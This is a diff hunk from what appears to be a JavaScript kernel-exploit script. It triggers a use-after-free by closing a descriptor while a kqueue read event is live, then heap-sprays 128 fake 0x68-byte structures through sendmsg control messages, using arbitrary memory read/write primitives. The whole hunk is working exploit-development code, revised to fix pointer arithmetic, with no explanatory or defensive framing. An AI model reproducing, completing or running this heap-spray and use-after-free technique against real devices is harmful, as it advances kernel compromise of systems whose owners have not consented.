@@ -383,25 +383,25 @@ async function probe_main() {
         fn.close.invoke(apm_fd);
         logger.info('UAF test: apm_fd closed while EVFILT_READ knote live');
 
-        // Spray 128 fake 0x68-byte structs via sendmsg iov
-        // (same technique as afterglow — fill with 0x41 to detect UAF writes)
-        const NUM_IOV = 7;  // 7 * 0x10 = 0x70 covers 0x68 bytes in sendmsg ctl
+        // Spray 128 fake 0x68-byte structs via sendmsg cmsg
+        // mem.alloc() returns a plain BigInt; use BigInt arithmetic for offsets.
         const spray_buf = mem.alloc(0x70 * 128 + 0x100);
         const msghdr    = mem.alloc(56);  // sizeof(struct msghdr) = 56
         for (let s = 0; s < 128; s++) {
           // Build fake cmsg header + 0x68-byte payload (all 0x41)
           const off = s * 0x70;
           for (let i = 0; i < 0x70; i++) arw.view(spray_buf).setUint8(off + i, 0x41);
-          // cmsg_len = 0x68 + CMSG_ALIGN(sizeof(cmsghdr)) = 0x68 + 0xc = 0x74? use 0x70
-          arw.view(spray_buf).setUint32(off, 0x70, true);   // cmsg_len
-          arw.view(spray_buf).setInt32(off + 4, AF_INET6, true); // cmsg_level
-          arw.view(spray_buf).setInt32(off + 8, 0, true);   // cmsg_type = 0
+          arw.view(spray_buf).setUint32(off, 0x70, true);         // cmsg_len
+          arw.view(spray_buf).setInt32(off + 4, AF_INET6, true);  // cmsg_level
+          arw.view(spray_buf).setInt32(off + 8, 0, true);         // cmsg_type
 
-          // msghdr: msg_control = spray_buf+off, msg_controllen = 0x70
+          // msghdr: msg_control = spray_buf + off  (two 32-bit writes for 64-bit ptr)
           for (let i = 0; i < 56; i++) arw.view(msghdr).setUint8(i, 0);
-          // msg_control = spray_buf+off (BigInt → write as 8-byte ptr)
-          const ctl_ptr = spray_buf.add(off);
-          arw.view(msghdr).setBigInt64(24, ctl_ptr.value(), true);
+          const ctl_addr = spray_buf + BigInt(off);  // BigInt arithmetic
+          const lo32 = Number(ctl_addr & 0xFFFFFFFFn);
+          const hi32 = Number((ctl_addr >> 32n) & 0xFFFFFFFFn);
+          arw.view(msghdr).setUint32(24, lo32, true);  // msg_control lo
+          arw.view(msghdr).setUint32(28, hi32, true);  // msg_control hi
           arw.view(msghdr).setUint32(32, 0x70, true);  // msg_controllen
 
           const sock = fn.socket.invoke(AF_INET6, SOCK_DGRAM, 0);
